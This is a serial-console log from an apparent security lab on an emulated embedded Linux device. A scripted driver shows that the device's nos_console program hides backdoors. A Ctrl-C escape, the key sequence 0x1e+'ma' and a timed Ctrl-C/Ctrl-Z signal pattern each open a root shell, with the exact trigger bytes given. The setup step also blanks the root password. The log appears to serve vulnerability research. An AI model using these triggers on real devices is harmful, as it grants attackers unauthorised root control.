@@ -1,0 +1,312 @@
+[    0.000000] Booting Linux on physical CPU 0x0
+
+<<< [lab driver] ---- step 1_boot_to_console_root_shell ---- >>>
+[    0.000000] Linux version 6.6.90 (tangzhizhuo@manakaao) (Ubuntu clang version 21.1.8 (6ubuntu1), GNU ld (GNU Binutils for Debian) 2.40) #2 Tue Dec 29 03:58:42 CST 2026
+[    0.000000] CPU: ARMv7 Processor [414fc0f0] revision 0 (ARMv7), cr=52c53c7d
+[    0.000000] CPU: div instructions available: patching division code
+[    0.000000] CPU: PIPT / VIPT nonaliasing data cache, PIPT instruction cache
+[    0.000000] OF: fdt: Machine model: linux,dummy-virt
+[    0.000000] random: crng init done
+[    0.000000] earlycon: pl11 at MMIO 0x09000000 (options '')
+[    0.000000] printk: bootconsole [pl11] enabled
+[    0.003942] CPU0: Spectre v2: firmware did not set auxiliary control register IBE bit, system vulnerable
+mkdir: can't create directory '/root': File exists
+mknod: /dev/ttyS1: File exists
+[    1.494995] MTDSB: Device #2 doesn't appear to exist
+[    1.494995] 
+mount: mounting /dev/mtdblock2 on /mnt/flash failed: No such device
+Formating NandFlash, Please wait......
+ubidetach: option requires an argument -- 'm'
+Use -h for help
+ubiattach: option requires an argument -- 'm'
+Use -h for help
+Formating Done!
+[   17.742041] module (missing .modinfo section or name field): .gnu.linkonce.this_module section size must match the kernel's built struct module size at run time
+insmod: can't insert '/lib/modules/linux-kernel-bde.ko': invalid module format
+[   17.753733] module (missing .modinfo section or name field): .gnu.linkonce.this_module section size must match the kernel's built struct module size at run time
+insmod: can't insert '/lib/modules/linux-user-bde.ko': invalid module format
+libubi: error!: cannot get information about "/dev/ubi0"
+        error 2 (No such file or directory)
+ubimkvol: error!: error while probing "/dev/ubi0"
+          error 2 (No such file or directory)
+mount: mounting ubi0_0 on /mnt/nandflash failed: No such device
+[   18.625101] module (missing .modinfo section or name field): .gnu.linkonce.this_module section size must match the kernel's built struct module size at run time
+insmod: can't insert '/lib/modules/reserved_ram_kernel.ko': invalid module format
+[   18.636623] module (missing .modinfo section or name field): .gnu.linkonce.this_module section size must match the kernel's built struct module size at run time
+insmod: can't insert '/lib/modules/interrupt_kernel.ko': invalid module format
+[   18.648135] module (missing .modinfo section or name field): .gnu.linkonce.this_module section size must match the kernel's built struct module size at run time
+insmod: can't insert '/lib/modules/gpio_kernel.ko': invalid module format
+[   18.660059] module (missing .modinfo section or name field): .gnu.linkonce.this_module section size must match the kernel's built struct module size at run time
+insmod: can't insert '/lib/modules/cpld_kernel.ko': invalid module format
+reg_map_init fail!
+mknod: /dev/cpld: File exists
+cpld init error!
+cpld init fail:-1!
+mknod: /dev/intdrv: File exists
+bsp_int_init fail!
+bsp interrupt init fail:-1!
+open /dev/mtd2 fail
+open /dev/mtd2 fail
+i2c init fail:-1!
+reserved ram open fail!
+reserved ram init fail:-1!
+recv signal 11, tid 82
+/ # id; echo --; grep -n "" /etc/inittab; echo --; sed -n "10,20p" /etc/profile;
+
+
+<<< [lab driver] ---- step 2_console_shell_is_root_without_login ---- >>>
+
+<<< [lab driver -> serial console] type: id; echo --; grep -n "" /etc/inittab; echo --; sed -n "10,20p" /etc/profile; echo --; ps -o pid,ppid,pgid,tty,comm | grep -v "\["; echo --; grep -E "^(Name|Tgid|Pid|PPid|Uid|Gid):" /proc/$$/status; echo STEP2"_DONE" (hex 69 64 3b 20 65 63 68 6f 20 2d 2d 3b 20 67 72 65 70 20 2d 6e 20 22 22 20 2f 65 74 63 2f 69 6e 69 74 74 61 62 3b 20 65 63 68 6f 20 2d 2d 3b 20 73 65 64 20 2d 6e 20 22 31 30 2c 32 30 70 22 20 2f 65 74 63 2f 70 72 6f 66 69 6c 65 3b 20 65 63 68 6f 20 2d 2d 3b 20 70 73 20 2d 6f 20 70 69 64 2c 70 70 69 64 2c 70 67 69 64 2c 74 74 79 2c 63 6f 6d 6d 20 7c 20 67 72 65 70 20 2d 76 20 22 5c 5b 22 3b 20 65 63 68 6f 20 2d 2d 3b 20 67 72 65 70 20 2d 45 20 22 5e 28 4e 61 6d 65 7c 54 67 69 64 7c 50 69 64 7c 50 50 69 64 7c 55 69 64 7c 47 69 64 29 3a 22 20 2f 70 72 6f 63 2f 24 24 2f 73 74 61 74 75 73 3b 20 65 63 68 6f 20 53 54 45 50 32 22 5f 44 4f 4e 45 22 0a) >>>
+ echo --; ps -o pid,ppid,pgid,tty,comm | grep -v "\["; echo --; grep -E "^(Name|
+
+Tgid|Pid|PPid|Uid|Gid):" /proc/$$/status; echo STEP2"_DONE"
+uid=0 gid=0
+--
+1:::sysinit:/etc/init.sh
+2:console::respawn:-/bin/sh
+3:::restart:/sbin/init
+4:
+--
+if ps |grep "\ \ ./nos" >dev/null 2>&1; then
+        echo "the process(nos) is already existed!"
+else
+        ./nos &
+fi
+echo "-17" > /proc/self/oom_adj
+if ps |grep "\ \ ./nos_console" >dev/null 2>&1; then
+        echo "the nos_console is already existed!"
+else
+        ./nos_console
+fi
+--
+PID   PPID  PGID  TT     COMMAND
+    1     0     1 ?      init
+    2     0     0 ?      kthreadd
+    3     2     0 ?      pool_workqueue_
+    4     2     0 ?      kworker/0:0-eve
+    5     2     0 ?      kworker/0:0H
+    6     2     0 ?      kworker/u2:0-ev
+    7     2     0 ?      kworker/R-mm_pe
+    8     2     0 ?      ksoftirqd/0
+    9     2     0 ?      kdevtmpfs
+   10     2     0 ?      kworker/R-inet_
+   11     2     0 ?      kworker/0:1
+   12     2     0 ?      oom_reaper
+   13     2     0 ?      kworker/R-write
+   14     2     0 ?      kcompactd0
+   15     2     0 ?      kworker/R-kbloc
+   16     2     0 ?      kswapd0
+   17     2     0 ?      kworker/u2:1-ev
+   18     2     0 ?      kworker/R-mld
+   19     2     0 ?      kworker/R-ipv6_
+   20     2     0 ?      kworker/u2:2-ev
+   74     1    74 204,64 sh
+   82    74    82 204,64 nos
+  105    74   105 204,64 ps
+  106    74   105 204,64 grep
+--
+Name:	sh
+Tgid:	74
+Pid:	74
+PPid:	1
+Uid:	0	0	0	0
+Gid:	0	0	0	0
+STEP2_DONE
+/ # echo "nos_pid file: $(cat /tmp/nos_pid 2>&1)"; ./nos_console; echo "nos_cons
+
+
+<<< [lab driver] ---- step 3_nos_console_exits_without_bcm_driver ---- >>>
+
+<<< [lab driver -> serial console] type: echo "nos_pid file: $(cat /tmp/nos_pid 2>&1)"; ./nos_console; echo "nos_console status=$?"; ls -l /dev/reservedramdrv; echo STEP3"_DONE" (hex 65 63 68 6f 20 22 6e 6f 73 5f 70 69 64 20 66 69 6c 65 3a 20 24 28 63 61 74 20 2f 74 6d 70 2f 6e 6f 73 5f 70 69 64 20 32 3e 26 31 29 22 3b 20 2e 2f 6e 6f 73 5f 63 6f 6e 73 6f 6c 65 3b 20 65 63 68 6f 20 22 6e 6f 73 5f 63 6f 6e 73 6f 6c 65 20 73 74 61 74 75 73 3d 24 3f 22 3b 20 6c 73 20 2d 6c 20 2f 64 65 76 2f 72 65 73 65 72 76 65 64 72 61 6d 64 72 76 3b 20 65 63 68 6f 20 53 54 45 50 33 22 5f 44 4f 4e 45 22 0a) >>>
+ole status=$?"; ls -l /dev/reservedramdrv; echo STEP3"_DONE"
+nos_pid file: 82
+nos_console status=255
+crwxrwxrwx    1 0        0          10, 100 Jan  1 00:00 /dev/reservedramdrv
+STEP3_DONE
+/ # rm -f /dev/reservedramdrv; dd if=/dev/zero of=/dev/reservedramdrv bs=1024 co
+
+
+<<< [lab driver] ---- step 4_lab_driver_node_stand_in ---- >>>
+
+<<< [lab driver -> serial console] type: rm -f /dev/reservedramdrv; dd if=/dev/zero of=/dev/reservedramdrv bs=1024 count=1024; ls -l /dev/reservedramdrv; echo STEP4"_DONE" (hex 72 6d 20 2d 66 20 2f 64 65 76 2f 72 65 73 65 72 76 65 64 72 61 6d 64 72 76 3b 20 64 64 20 69 66 3d 2f 64 65 76 2f 7a 65 72 6f 20 6f 66 3d 2f 64 65 76 2f 72 65 73 65 72 76 65 64 72 61 6d 64 72 76 20 62 73 3d 31 30 32 34 20 63 6f 75 6e 74 3d 31 30 32 34 3b 20 6c 73 20 2d 6c 20 2f 64 65 76 2f 72 65 73 65 72 76 65 64 72 61 6d 64 72 76 3b 20 65 63 68 6f 20 53 54 45 50 34 22 5f 44 4f 4e 45 22 0a) >>>
+unt=1024; ls -l /dev/reservedramdrv; echo STEP4"_DONE"
+1024+0 records in
+1024+0 records out
+1048576 bytes (1.0MB) copied, 0.095117 seconds, 10.5MB/s
+-rw-r--r--    1 0        0          1048576 Jan  1 00:00 /dev/reservedramdrv
+STEP4_DONE
+/ # ./nos_console; echo "nos_console status=$?"
+
+<<< [lab driver] ---- step 5_ctrl_c_while_nos_console_waits_for_cli ---- >>>
+
+<<< [lab driver -> serial console] type: ./nos_console; echo "nos_console status=$?" (hex 2e 2f 6e 6f 73 5f 63 6f 6e 73 6f 6c 65 3b 20 65 63 68 6f 20 22 6e 6f 73 5f 63 6f 6e 73 6f 6c 65 20 73 74 61 74 75 73 3d 24 3f 22 0a) >>>
+
+<<< [lab driver] nos_console is now looping on connect(127.0.0.1:8686) once per second: no CLI server listens >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-C (byte 0x03 = SIGINT) on the serial console (hex 03) >>>
+^C/ # echo NESTED_SHELL_AFTER_CTRL_C; id; p=$$; for i in 1 2 3 4 5; do echo "  pid
+
+
+<<< [lab driver -> serial console] type: echo NESTED_SHELL_AFTER_CTRL_C; id; p=$$; for i in 1 2 3 4 5; do echo "  pid $p = $(cat /proc/$p/comm)"; p=$(grep PPid: /proc/$p/status | cut -f2); done; echo STEP5"_DONE" (hex 65 63 68 6f 20 4e 45 53 54 45 44 5f 53 48 45 4c 4c 5f 41 46 54 45 52 5f 43 54 52 4c 5f 43 3b 20 69 64 3b 20 70 3d 24 24 3b 20 66 6f 72 20 69 20 69 6e 20 31 20 32 20 33 20 34 20 35 3b 20 64 6f 20 65 63 68 6f 20 22 20 20 70 69 64 20 24 70 20 3d 20 24 28 63 61 74 20 2f 70 72 6f 63 2f 24 70 2f 63 6f 6d 6d 29 22 3b 20 70 3d 24 28 67 72 65 70 20 50 50 69 64 3a 20 2f 70 72 6f 63 2f 24 70 2f 73 74 61 74 75 73 20 7c 20 63 75 74 20 2d 66 32 29 3b 20 64 6f 6e 65 3b 20 65 63 68 6f 20 53 54 45 50 35 22 5f 44 4f 4e 45 22 0a) >>>
+ $p = $(cat /proc/$p/comm)"; p=$(grep PPid: /proc/$p/status | cut -f2); done; ec
+
+ho STEP5"_DONE"
+NESTED_SHELL_AFTER_CTRL_C
+uid=0 gid=0
+  pid 117 = sh
+  pid 116 = sh
+  pid 115 = nos_console
+  pid 74 = sh
+  pid 1 = init
+STEP5_DONE
+/ # exit
+
+<<< [lab driver -> serial console] type: exit (leave the nested shell) (hex 65 78 69 74 0a) >>>
+
+<<< [lab driver] ---- step 6_lab_listeners_for_tcp_8686_and_tcp_8989 ---- >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-C again (same escape) - the following lines are LAB SET-UP typed into that shell (hex 03) >>>
+^C/ # echo "root::0:0:root:/:/bin/sh" > /etc/passwd; echo "8686 stream tcp nowait 
+
+
+<<< [lab driver -> serial console] type: echo "root::0:0:root:/:/bin/sh" > /etc/passwd; echo "8686 stream tcp nowait root /bin/dd dd of=/tmp/fwd.log conv=notrunc" > /tmp/inetd.conf; echo "8989 stream tcp nowait root /bin/dd dd of=/tmp/bcm.log conv=notrunc" >> /tmp/inetd.conf; inetd -f -e /tmp/inetd.conf & sleep 2; netstat -lnt; ps -o pid,ppid,comm | grep -E "inetd|nos_console"; echo STEP6"_DONE" (hex 65 63 68 6f 20 22 72 6f 6f 74 3a 3a 30 3a 30 3a 72 6f 6f 74 3a 2f 3a 2f 62 69 6e 2f 73 68 22 20 3e 20 2f 65 74 63 2f 70 61 73 73 77 64 3b 20 65 63 68 6f 20 22 38 36 38 36 20 73 74 72 65 61 6d 20 74 63 70 20 6e 6f 77 61 69 74 20 72 6f 6f 74 20 2f 62 69 6e 2f 64 64 20 64 64 20 6f 66 3d 2f 74 6d 70 2f 66 77 64 2e 6c 6f 67 20 63 6f 6e 76 3d 6e 6f 74 72 75 6e 63 22 20 3e 20 2f 74 6d 70 2f 69 6e 65 74 64 2e 63 6f 6e 66 3b 20 65 63 68 6f 20 22 38 39 38 39 20 73 74 72 65 61 6d 20 74 63 70 20 6e 6f 77 61 69 74 20 72 6f 6f 74 20 2f 62 69 6e 2f 64 64 20 64 64 20 6f 66 3d 2f 74 6d 70 2f 62 63 6d 2e 6c 6f 67 20 63 6f 6e 76 3d 6e 6f 74 72 75 6e 63 22 20 3e 3e 20 2f 74 6d 70 2f 69 6e 65 74 64 2e 63 6f 6e 66 3b 20 69 6e 65 74 64 20 2d 66 20 2d 65 20 2f 74 6d 70 2f 69 6e 65 74 64 2e 63 6f 6e 66 20 26 20 73 6c 65 65 70 20 32 3b 20 6e 65 74 73 74 61 74 20 2d 6c 6e 74 3b 20 70 73 20 2d 6f 20 70 69 64 2c 70 70 69 64 2c 63 6f 6d 6d 20 7c 20 67 72 65 70 20 2d 45 20 22 69 6e 65 74 64 7c 6e 6f 73 5f 63 6f 6e 73 6f 6c 65 22 3b 20 65 63 68 6f 20 53 54 45 50 36 22 5f 44 4f 4e 45 22 0a) >>>
+root /bin/dd dd of=/tmp/fwd.log conv=notrunc" > /tmp/inetd.conf; echo "8989 stre
+
+am tcp nowait root /bin/dd dd of=/tmp/bcm.log conv=notrunc" >> /tmp/inetd.conf; 
+
+inetd -f -e /tmp/inetd.conf & sleep 2; netstat -lnt; ps -o pid,ppid,comm | grep 
+
+-E "inetd|nos_console"; echo STEP6"_DONE"
+Active Internet connections (only servers)
+Proto Recv-Q Send-Q Local Address           Foreign Address         State       
+tcp        0      0 0.0.0.0:8686            0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:8989            0.0.0.0:*               LISTEN      
+  115    74 nos_console
+  141   140 inetd
+STEP6_DONE
+~ # exit
+
+<<< [lab driver -> serial console] type: exit (leave the set-up shell; nos_console now connects to tcp/8686) (hex 65 78 69 74 0a) >>>
+
+<<< [lab driver] nos_console is attached to 127.0.0.1:8686 and has put the tty into no-echo mode: everything typed now goes to nos_console >>>
+
+<<< [lab driver] ---- step 7_hidden_0x1e_ma_sequence_spawns_root_shell ---- >>>
+
+<<< [lab driver -> serial console] ordinary keystrokes "hello" + Enter (hex 68 65 6c 6c 6f 0a) >>>
+
+<<< [lab driver -> serial console] 0x1e + "xyz": a 0x1e-led sequence that is NOT one of the hidden ones (hex 1e 78 79 7a) >>>
+
+<<< [lab driver -> serial console] HIDDEN SEQUENCE: 0x1e + "ma" (Ctrl-^ m a) (hex 1e 6d 61) >>>
+~ # echo NESTED_SHELL_AFTER_0x1E_MA; id; p=$$; for i in 1 2 3 4 5; do echo "  pi
+
+
+<<< [lab driver -> serial console] type: echo NESTED_SHELL_AFTER_0x1E_MA; id; p=$$; for i in 1 2 3 4 5; do echo "  pid $p = $(cat /proc/$p/comm)"; p=$(grep PPid: /proc/$p/status | cut -f2); done; echo "-- bytes nos_console forwarded to 127.0.0.1:8686 so far:"; od -A d -c /tmp/fwd.log; echo STEP7"_DONE" (hex 65 63 68 6f 20 4e 45 53 54 45 44 5f 53 48 45 4c 4c 5f 41 46 54 45 52 5f 30 78 31 45 5f 4d 41 3b 20 69 64 3b 20 70 3d 24 24 3b 20 66 6f 72 20 69 20 69 6e 20 31 20 32 20 33 20 34 20 35 3b 20 64 6f 20 65 63 68 6f 20 22 20 20 70 69 64 20 24 70 20 3d 20 24 28 63 61 74 20 2f 70 72 6f 63 2f 24 70 2f 63 6f 6d 6d 29 22 3b 20 70 3d 24 28 67 72 65 70 20 50 50 69 64 3a 20 2f 70 72 6f 63 2f 24 70 2f 73 74 61 74 75 73 20 7c 20 63 75 74 20 2d 66 32 29 3b 20 64 6f 6e 65 3b 20 65 63 68 6f 20 22 2d 2d 20 62 79 74 65 73 20 6e 6f 73 5f 63 6f 6e 73 6f 6c 65 20 66 6f 72 77 61 72 64 65 64 20 74 6f 20 31 32 37 2e 30 2e 30 2e 31 3a 38 36 38 36 20 73 6f 20 66 61 72 3a 22 3b 20 6f 64 20 2d 41 20 64 20 2d 63 20 2f 74 6d 70 2f 66 77 64 2e 6c 6f 67 3b 20 65 63 68 6f 20 53 54 45 50 37 22 5f 44 4f 4e 45 22 0a) >>>
+d $p = $(cat /proc/$p/comm)"; p=$(grep PPid: /proc/$p/status | cut -f2); done; e
+
+cho "-- bytes nos_console forwarded to 127.0.0.1:8686 so far:"; od -A d -c /tmp/
+
+fwd.log; echo STEP7"_DONE"
+NESTED_SHELL_AFTER_0x1E_MA
+uid=0(root) gid=0
+  pid 148 = sh
+  pid 147 = sh
+  pid 115 = nos_console
+  pid 74 = sh
+  pid 1 = init
+-- bytes nos_console forwarded to 127.0.0.1:8686 so far:
+0000000  \n  \0   h   e   l   l   o  \n 036   x   y   z
+0000012
+STEP7_DONE
+~ # exit
+
+<<< [lab driver -> serial console] type: exit (leave the nested shell) (hex 65 78 69 74 0a) >>>
+
+<<< [lab driver] ---- step 8_signal_sequence_control_without_3s_tick ---- >>>
+
+<<< [lab driver -> serial console] harmless key "a" (re-arms the 3 s alarm, resets the backdoor state) (hex 61) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-C (SIGINT, +3) (hex 03) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-Z (SIGTSTP, +26) (hex 1a) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-C (SIGINT, +3) (hex 03) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-C (SIGINT, +3) (hex 03) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-Z (SIGTSTP, +26) (hex 1a) >>>
+
+<<< [lab driver] no shell appeared after ^C ^Z ^C ^C ^Z without the 3-second pause >>>
+
+<<< [lab driver -> serial console] type: id + Enter (goes to nos_console, not to a shell) (hex 69 64 0a) >>>
+
+<<< [lab driver] ---- step 9_signal_backdoor_sequence_spawns_root_shell ---- >>>
+
+<<< [lab driver -> serial console] harmless key "a" (re-arms the 3 s alarm, resets the backdoor state) (hex 61) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-C (SIGINT, +3)                      -> running sum 3  = backdoor_key[0] (hex 03) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-Z (SIGTSTP, +26)                    -> running sum 29 = backdoor_key[1] (hex 1a) >>>
+
+<<< [lab driver] waiting 3.9 s: nos_console is idle, so its 3-second alarm fires (SIGALRM, +0) -> sum 29 = backdoor_key[2] >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-C (SIGINT, +3)                      -> running sum 32 = backdoor_key[3] (hex 03) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-C (SIGINT, +3)                      -> running sum 35 = backdoor_key[4] (hex 03) >>>
+
+<<< [lab driver -> serial console] CONTROL KEY: Ctrl-Z (SIGTSTP, +26)                    -> running sum 61 = backdoor_key[5] -> shell (hex 1a) >>>
+~ # echo NESTED_SHELL_AFTER_SIGNAL_SEQUENCE; id; p=$$; for i in 1 2 3 4 5; do ec
+
+
+<<< [lab driver -> serial console] type: echo NESTED_SHELL_AFTER_SIGNAL_SEQUENCE; id; p=$$; for i in 1 2 3 4 5; do echo "  pid $p = $(cat /proc/$p/comm)"; p=$(grep PPid: /proc/$p/status | cut -f2); done; echo STEP9"_DONE" (hex 65 63 68 6f 20 4e 45 53 54 45 44 5f 53 48 45 4c 4c 5f 41 46 54 45 52 5f 53 49 47 4e 41 4c 5f 53 45 51 55 45 4e 43 45 3b 20 69 64 3b 20 70 3d 24 24 3b 20 66 6f 72 20 69 20 69 6e 20 31 20 32 20 33 20 34 20 35 3b 20 64 6f 20 65 63 68 6f 20 22 20 20 70 69 64 20 24 70 20 3d 20 24 28 63 61 74 20 2f 70 72 6f 63 2f 24 70 2f 63 6f 6d 6d 29 22 3b 20 70 3d 24 28 67 72 65 70 20 50 50 69 64 3a 20 2f 70 72 6f 63 2f 24 70 2f 73 74 61 74 75 73 20 7c 20 63 75 74 20 2d 66 32 29 3b 20 64 6f 6e 65 3b 20 65 63 68 6f 20 53 54 45 50 39 22 5f 44 4f 4e 45 22 0a) >>>
+ho "  pid $p = $(cat /proc/$p/comm)"; p=$(grep PPid: /proc/$p/status | cut -f2);
+
+ done; echo STEP9"_DONE"
+NESTED_SHELL_AFTER_SIGNAL_SEQUENCE
+uid=0(root) gid=0
+  pid 172 = sh
+  pid 171 = sh
+  pid 115 = nos_console
+  pid 74 = sh
+  pid 1 = init
+STEP9_DONE
+~ # exit
+
+<<< [lab driver -> serial console] type: exit (leave the nested shell) (hex 65 78 69 74 0a) >>>
+
+<<< [lab driver] ---- step 10_hidden_0x1e_bcm_relays_console_to_tcp_8989 ---- >>>
+
+<<< [lab driver -> serial console] HIDDEN SEQUENCE: 0x1e + "bcm" (Ctrl-^ b c m) (hex 1e 62 63 6d) >>>
+
+<<< [lab driver -> serial console] ordinary keystrokes (now relayed by dcn_bcm_shell) (hex 72 65 6c 61 79 2d 74 65 73 74 2d 66 72 6f 6d 2d 63 6f 6e 73 6f 6c 65 0a) >>>
+
+<<< [lab driver -> serial console] RELAY EXIT SEQUENCE: 0x1e + "exit" (hex 1e 65 78 69 74) >>>
+
+<<< [lab driver] ---- step 11_hidden_0x1e_lsh_terminates_nos_console_and_dumps_logs ---- >>>
+
+<<< [lab driver -> serial console] HIDDEN SEQUENCE: 0x1e + "lsh" (Ctrl-^ l s h) (hex 1e 6c 73 68) >>>
+nos_console status=255
+~ # echo "-- bytes forwarded to 127.0.0.1:8686 (stand-in for the dcnos CLI chann
+
+
+<<< [lab driver -> serial console] type: echo "-- bytes forwarded to 127.0.0.1:8686 (stand-in for the dcnos CLI channel):"; od -A d -c /tmp/fwd.log; echo "-- bytes relayed to 127.0.0.1:8989 (stand-in for the local shell port):"; od -A d -c /tmp/bcm.log; ps -o pid,ppid,comm | grep -E "inetd|nos_console|dd"; echo; id; echo STEP11"_DONE" (hex 65 63 68 6f 20 22 2d 2d 20 62 79 74 65 73 20 66 6f 72 77 61 72 64 65 64 20 74 6f 20 31 32 37 2e 30 2e 30 2e 31 3a 38 36 38 36 20 28 73 74 61 6e 64 2d 69 6e 20 66 6f 72 20 74 68 65 20 64 63 6e 6f 73 20 43 4c 49 20 63 68 61 6e 6e 65 6c 29 3a 22 3b 20 6f 64 20 2d 41 20 64 20 2d 63 20 2f 74 6d 70 2f 66 77 64 2e 6c 6f 67 3b 20 65 63 68 6f 20 22 2d 2d 20 62 79 74 65 73 20 72 65 6c 61 79 65 64 20 74 6f 20 31 32 37 2e 30 2e 30 2e 31 3a 38 39 38 39 20 28 73 74 61 6e 64 2d 69 6e 20 66 6f 72 20 74 68 65 20 6c 6f 63 61 6c 20 73 68 65 6c 6c 20 70 6f 72 74 29 3a 22 3b 20 6f 64 20 2d 41 20 64 20 2d 63 20 2f 74 6d 70 2f 62 63 6d 2e 6c 6f 67 3b 20 70 73 20 2d 6f 20 70 69 64 2c 70 70 69 64 2c 63 6f 6d 6d 20 7c 20 67 72 65 70 20 2d 45 20 22 69 6e 65 74 64 7c 6e 6f 73 5f 63 6f 6e 73 6f 6c 65 7c 64 64 22 3b 20 65 63 68 6f 3b 20 69 64 3b 20 65 63 68 6f 20 53 54 45 50 31 31 22 5f 44 4f 4e 45 22 0a) >>>
+el):"; od -A d -c /tmp/fwd.log; echo "-- bytes relayed to 127.0.0.1:8989 (stand-
+
+in for the local shell port):"; od -A d -c /tmp/bcm.log; ps -o pid,ppid,comm | g
+
+rep -E "inetd|nos_console|dd"; echo; id; echo STEP11"_DONE"
+-- bytes forwarded to 127.0.0.1:8686 (stand-in for the dcnos CLI channel):
+0000000  \n  \0   h   e   l   l   o  \n 036   x   y   z       a 003 032
+0000016 003 003 032  \0   i   d  \n   a 003 032  \0 003 003  \0  \0 036
+0000032   b   c   m  \0
+0000036
+-- bytes relayed to 127.0.0.1:8989 (stand-in for the local shell port):
+0000000  \n   r   e   l   a   y   -   t   e   s   t   -   f   r   o   m
+0000016   -   c   o   n   s   o   l   e  \n   t
+0000026
+    2     0 kthreadd
+  141     1 inetd
+  146   141 dd
+
+uid=0(root) gid=0
+STEP11_DONE
+~ # 
